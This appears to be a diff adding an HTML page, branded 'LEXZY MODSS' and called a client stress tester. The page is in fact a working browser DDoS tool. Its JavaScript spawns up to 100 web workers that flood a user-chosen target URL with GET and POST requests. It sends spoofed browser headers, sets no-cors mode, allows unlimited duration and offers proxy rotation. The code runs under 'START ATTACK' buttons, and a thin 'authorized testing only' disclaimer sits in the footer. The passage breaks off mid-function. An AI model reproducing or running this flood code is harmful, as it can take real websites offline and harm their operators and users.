@@ -1,0 +1,565 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>⚡ LEXZY MODSS - CLIENT-SIDE STRESS TEST ⚡</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0c0c0c, #1a1a2e);
+            color: #00ff41;
+            font-family: 'Consolas', 'Monaco', monospace;
+            min-height: 100vh;
+            padding: 20px;
+            overflow-x: hidden;
+        }
+
+        .glitch-text {
+            font-size: 2.5rem;
+            text-align: center;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            text-shadow: 
+                0 0 10px #00ff41,
+                0 0 20px #00ff41,
+                0 0 40px #00ff41;
+            margin-bottom: 20px;
+            animation: glitch 3s infinite;
+        }
+
+        @keyframes glitch {
+            0%, 100% { transform: translate(0); }
+            20% { transform: translate(-2px, 2px); }
+            40% { transform: translate(-2px, -2px); }
+            60% { transform: translate(2px, 2px); }
+            80% { transform: translate(2px, -2px); }
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            background: rgba(0, 0, 0, 0.8);
+            border: 2px solid #00ff41;
+            border-radius: 10px;
+            padding: 25px;
+            box-shadow: 0 0 30px rgba(0, 255, 65, 0.3);
+        }
+
+        .panel {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+
+        .input-group {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        label {
+            font-size: 1.1rem;
+            color: #00cc33;
+            font-weight: bold;
+        }
+
+        input, select, button {
+            padding: 12px 15px;
+            background: rgba(0, 20, 0, 0.7);
+            border: 1px solid #00ff41;
+            border-radius: 5px;
+            color: #00ff41;
+            font-size: 1rem;
+            transition: all 0.3s;
+        }
+
+        input:focus, select:focus {
+            outline: none;
+            box-shadow: 0 0 15px #00ff41;
+            background: rgba(0, 30, 0, 0.8);
+        }
+
+        .btn-group {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 15px;
+            margin-top: 20px;
+        }
+
+        button {
+            flex: 1;
+            min-width: 150px;
+            cursor: pointer;
+            font-weight: bold;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        button:hover {
+            background: #00ff41;
+            color: #000;
+            transform: translateY(-2px);
+        }
+
+        button:active {
+            transform: translateY(1px);
+        }
+
+        #startBtn {
+            background: linear-gradient(45deg, #ff0000, #ff3300);
+            border-color: #ff0000;
+        }
+
+        #startBtn:hover {
+            background: linear-gradient(45deg, #ff3300, #ff0000);
+        }
+
+        #stopBtn {
+            background: linear-gradient(45deg, #004400, #006600);
+            border-color: #00aa00;
+        }
+
+        .stats-panel {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 15px;
+            margin: 25px 0;
+            padding: 20px;
+            background: rgba(0, 30, 0, 0.3);
+            border-radius: 8px;
+        }
+
+        .stat-box {
+            text-align: center;
+            padding: 15px;
+            background: rgba(0, 20, 0, 0.5);
+            border-radius: 5px;
+            border: 1px solid #00aa00;
+        }
+
+        .stat-value {
+            font-size: 2.5rem;
+            font-weight: bold;
+            color: #00ff41;
+            text-shadow: 0 0 10px #00ff41;
+        }
+
+        .stat-label {
+            font-size: 0.9rem;
+            color: #00aa00;
+            margin-top: 5px;
+        }
+
+        .log-container {
+            margin-top: 30px;
+            height: 400px;
+            overflow-y: auto;
+            background: rgba(0, 10, 0, 0.8);
+            border: 1px solid #00aa00;
+            border-radius: 5px;
+            padding: 15px;
+        }
+
+        .log-entry {
+            padding: 8px 10px;
+            margin-bottom: 5px;
+            background: rgba(0, 20, 0, 0.3);
+            border-left: 3px solid #00ff41;
+            font-size: 0.9rem;
+            word-break: break-all;
+        }
+
+        .log-success {
+            border-left-color: #00ff41;
+            color: #00ff41;
+        }
+
+        .log-error {
+            border-left-color: #ff0000;
+            color: #ff6666;
+        }
+
+        .log-warning {
+            border-left-color: #ffff00;
+            color: #ffff00;
+        }
+
+        .log-info {
+            border-left-color: #0088ff;
+            color: #66aaff;
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 30px;
+            padding: 15px;
+            color: #00aa00;
+            font-size: 0.9rem;
+            border-top: 1px solid #004400;
+        }
+
+        .worker-count {
+            display: inline-block;
+            padding: 5px 10px;
+            background: #ff3300;
+            color: white;
+            border-radius: 3px;
+            margin: 0 5px;
+        }
+
+        @media (max-width: 768px) {
+            .panel {
+                grid-template-columns: 1fr;
+            }
+            
+            .btn-group {
+                flex-direction: column;
+            }
+            
+            button {
+                min-width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="glitch-text">⚡ LEXZY MODSS - CLIENT STRESS TESTER ⚡</div>
+    
+    <div class="container">
+        <div class="panel">
+            <div class="input-group">
+                <label for="targetUrl">🎯 Target URL:</label>
+                <input type="text" id="targetUrl" placeholder="https://example.com" value="">
+                
+                <label for="attackMethod">⚔️ Attack Method:</label>
+                <select id="attackMethod">
+                    <option value="http">HTTP GET Flood</option>
+                    <option value="post">HTTP POST Flood</option>
+                    <option value="websocket">WebSocket Flood</option>
+                    <option value="mixed">Mixed Attack</option>
+                </select>
+            </div>
+            
+            <div class="input-group">
+                <label for="threads">🧵 Worker Threads:</label>
+                <input type="range" id="threads" min="1" max="100" value="20">
+                <span id="threadsValue">20</span>
+                
+                <label for="rate">🔥 Requests per Second (per thread):</label>
+                <input type="range" id="rate" min="1" max="100" value="10">
+                <span id="rateValue">10</span>
+                
+                <label for="duration">⏱️ Duration (seconds, 0 = infinite):</label>
+                <input type="number" id="duration" min="0" value="30">
+            </div>
+        </div>
+        
+        <div class="btn-group">
+            <button id="startBtn" onclick="startAttack()">🚀 START ATTACK</button>
+            <button id="stopBtn" onclick="stopAttack()">🛑 STOP ATTACK</button>
+            <button onclick="testTarget()">🔍 TEST TARGET</button>
+            <button onclick="clearLog()">🗑️ CLEAR LOG</button>
+            <button onclick="showAdvanced()">⚙️ ADVANCED OPTIONS</button>
+        </div>
+        
+        <div class="stats-panel">
+            <div class="stat-box">
+                <div class="stat-value" id="totalRequests">0</div>
+                <div class="stat-label">Total Requests</div>
+            </div>
+            <div class="stat-box">
+                <div class="stat-value" id="activeWorkers">0</div>
+                <div class="stat-label">Active Workers</div>
+            </div>
+            <div class="stat-box">
+                <div class="stat-value" id="requestsPerSec">0</div>
+                <div class="stat-label">Req/Sec</div>
+            </div>
+            <div class="stat-box">
+                <div class="stat-value" id="elapsedTime">0s</div>
+                <div class="stat-label">Elapsed Time</div>
+            </div>
+        </div>
+        
+        <div class="log-container" id="logContainer">
+            <!-- Log entries will appear here -->
+        </div>
+    </div>
+    
+    <div class="footer">
+        ⚠️ <strong>WARNING:</strong> For educational and authorized testing only. 
+        | Active Workers: <span class="worker-count" id="workerCountDisplay">0</span>
+        | Total Data Sent: <span id="dataSent">0 MB</span>
+    </div>
+
+    <script>
+        // Core Attack Engine
+        let attackActive = false;
+        let workers = [];
+        let stats = {
+            totalRequests: 0,
+            successful: 0,
+            failed: 0,
+            startTime: 0,
+            dataSent: 0
+        };
+
+        // Log system
+        function log(message, type = 'info') {
+            const logContainer = document.getElementById('logContainer');
+            const logEntry = document.createElement('div');
+            logEntry.className = `log-entry log-${type}`;
+            
+            const timestamp = new Date().toLocaleTimeString();
+            logEntry.innerHTML = `<strong>[${timestamp}]</strong> ${message}`;
+            
+            logContainer.appendChild(logEntry);
+            logContainer.scrollTop = logContainer.scrollHeight;
+            
+            // Update console
+            console.log(`[${type.toUpperCase()}] ${message}`);
+        }
+
+        // Update statistics display
+        function updateStats() {
+            document.getElementById('totalRequests').textContent = stats.totalRequests.toLocaleString();
+            document.getElementById('activeWorkers').textContent = workers.length;
+            document.getElementById('dataSent').textContent = (stats.dataSent / (1024 * 1024)).toFixed(2) + ' MB';
+            
+            if (stats.startTime > 0) {
+                const elapsed = Math.floor((Date.now() - stats.startTime) / 1000);
+                document.getElementById('elapsedTime').textContent = elapsed + 's';
+                
+                if (elapsed > 0) {
+                    const rps = Math.floor(stats.totalRequests / elapsed);
+                    document.getElementById('requestsPerSec').textContent = rps;
+                }
+            }
+        }
+
+        // Web Worker creation
+        function createWorker(workerId, targetUrl, method, rate) {
+            const workerCode = `
+                let requestCount = 0;
+                let dataSent = 0;
+                
+                self.onmessage = function(e) {
+                    const { action, targetUrl, method, rate } = e.data;
+                    
+                    if (action === 'start') {
+                        const interval = setInterval(() => {
+                            if (method === 'http' || method === 'mixed') {
+                                // HTTP GET request
+                                fetch(targetUrl, {
+                                    method: 'GET',
+                                    mode: 'no-cors',
+                                    cache: 'no-store',
+                                    headers: {
+                                        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
+                                        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+                                        'Accept-Language': 'en-US,en;q=0.5',
+                                        'Accept-Encoding': 'gzip, deflate, br',
+                                        'Connection': 'keep-alive',
+                                        'Upgrade-Insecure-Requests': '1',
+                                        'Cache-Control': 'no-cache',
+                                        'Pragma': 'no-cache'
+                                    }
+                                })
+                                .then(() => {
+                                    requestCount++;
+                                    dataSent += 500; // Approximate request size
+                                    self.postMessage({ type: 'success', count: requestCount, data: dataSent });
+                                })
+                                .catch(() => {
+                                    requestCount++;
+                                    self.postMessage({ type: 'failed', count: requestCount });
+                                });
+                            }
+                            
+                            if (method === 'post' || method === 'mixed') {
+                                // POST request with random data
+                                fetch(targetUrl, {
+                                    method: 'POST',
+                                    mode: 'no-cors',
+                                    headers: {
+                                        'Content-Type': 'application/json',
+                                        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+                                    },
+                                    body: JSON.stringify({
+                                        timestamp: Date.now(),
+                                        random: Math.random().toString(36).substring(7),
+                                        payload: 'x'.repeat(1000)
+                                    })
+                                })
+                                .catch(() => {});
+                            }
+                        }, 1000 / rate);
+                        
+                        // Store interval ID for cleanup
+                        self.intervalId = interval;
+                    }
+                    
+                    if (action === 'stop') {
+                        if (self.intervalId) {
+                            clearInterval(self.intervalId);
+                        }
+                        self.postMessage({ type: 'stopped', workerId: ${workerId} });
+                    }
+                };
+            `;
+
+            const blob = new Blob([workerCode], { type: 'application/javascript' });
+            const worker = new Worker(URL.createObjectURL(blob));
+            
+            worker.onmessage = function(e) {
+                if (e.data.type === 'success') {
+                    stats.totalRequests++;
+                    stats.successful++;
+                    stats.dataSent += e.data.data || 0;
+                } else if (e.data.type === 'failed') {
+                    stats.totalRequests++;
+                    stats.failed++;
+                } else if (e.data.type === 'stopped') {
+                    log(`Worker ${e.data.workerId} stopped`, 'warning');
+                }
+                updateStats();
+            };
+
+            return worker;
+        }
+
+        // Main attack function
+        function startAttack() {
+            const targetUrl = document.getElementById('targetUrl').value;
+            const attackMethod = document.getElementById('attackMethod').value;
+            const threadCount = parseInt(document.getElementById('threads').value);
+            const requestRate = parseInt(document.getElementById('rate').value);
+            const duration = parseInt(document.getElementById('duration').value);
+
+            if (!targetUrl || !targetUrl.startsWith('http')) {
+                log('❌ Invalid target URL. Must start with http:// or https://', 'error');
+                return;
+            }
+
+            if (attackActive) {
+                log('⚠️ Attack already running', 'warning');
+                return;
+            }
+
+            attackActive = true;
+            stats.startTime = Date.now();
+            workers = [];
+
+            log(`🚀 Starting attack on ${targetUrl}`, 'success');
+            log(`Method: ${attackMethod} | Threads: ${threadCount} | Rate: ${requestRate}/s`, 'info');
+
+            // Create worker threads
+            for (let i = 0; i < threadCount; i++) {
+                const worker = createWorker(i, targetUrl, attackMethod, requestRate);
+                worker.postMessage({
+                    action: 'start',
+                    targetUrl: targetUrl,
+                    method: attackMethod,
+                    rate: requestRate
+                });
+                workers.push(worker);
+                log(`Worker ${i} started`, 'info');
+            }
+
+            document.getElementById('workerCountDisplay').textContent = workers.length;
+            updateStats();
+
+            // Set duration timer if specified
+            if (duration > 0) {
+                log(`⏰ Attack will auto-stop in ${duration} seconds`, 'warning');
+                setTimeout(() => {
+                    if (attackActive) {
+                        stopAttack();
+                        log('⏰ Duration finished - Attack stopped', 'warning');
+                    }
+                }, duration * 1000);
+            }
+
+            // Update stats every second
+            stats.interval = setInterval(updateStats, 1000);
+        }
+
+        // Stop attack function
+        function stopAttack() {
+            if (!attackActive) return;
+
+            attackActive = false;
+            clearInterval(stats.interval);
+
+            // Stop all workers
+            workers.forEach((worker, index) => {
+                worker.postMessage({ action: 'stop' });
+                worker.terminate();
+            });
+
+            workers = [];
+            
+            log('🛑 Attack stopped by user', 'warning');
+            log(`📊 Final stats: ${stats.totalRequests} total requests, ${stats.successful} successful, ${stats.failed} failed`, 'info');
+            
+            document.getElementById('workerCountDisplay').textContent = '0';
+            updateStats();
+        }
+
+        // Test target function
+        function testTarget() {
+            const targetUrl = document.getElementById('targetUrl').value;
+            
+            if (!targetUrl) {
+                log('❌ Please enter a target URL first', 'error');
+                return;
+            }
+
+            log(`🔍 Testing connection to ${targetUrl}...`, 'info');
+            
+            fetch(targetUrl, { 
+                mode: 'no-cors',
+                cache: 'no-store'
+            })
+            .then(() => {
+                log('✅ Target is reachable (CORS bypassed)', 'success');
+            })
+            .catch((error) => {
+                log(`❌ Target may be blocking requests: ${error.message}`, 'error');
+            });
+        }
+
+        // Clear log function
+        function clearLog() {
+            document.getElementById('logContainer').innerHTML = '';
+            log('📝 Log cleared', 'warning');
+        }
+
+        // Show advanced options
+        function showAdvanced() {
+            const advancedHTML = `
+                <div class="input-group">
+                    <label for="customHeaders">📋 Custom Headers (JSON):</label>
+                    <textarea id="customHeaders" rows="3" placeholder='{"X-Attack": "true", "Referer": "https://google.com"}'></textarea>
+                    
+                    <label for="payloadSize">📦 Payload Size (bytes):</label>
+                    <input type="number" id="payloadSize" min="1" max="10000" value="1000">
+                    
+                    <label>
+                        <input type="checkbox" id="useProxy"> Use Proxy Rotation
+                    </label>
+                </div>
+            `;
+            
+            const container = document.querySelector('.container');
+            const btnGroup = document.querySelector('.btn-group');
+            container.inser
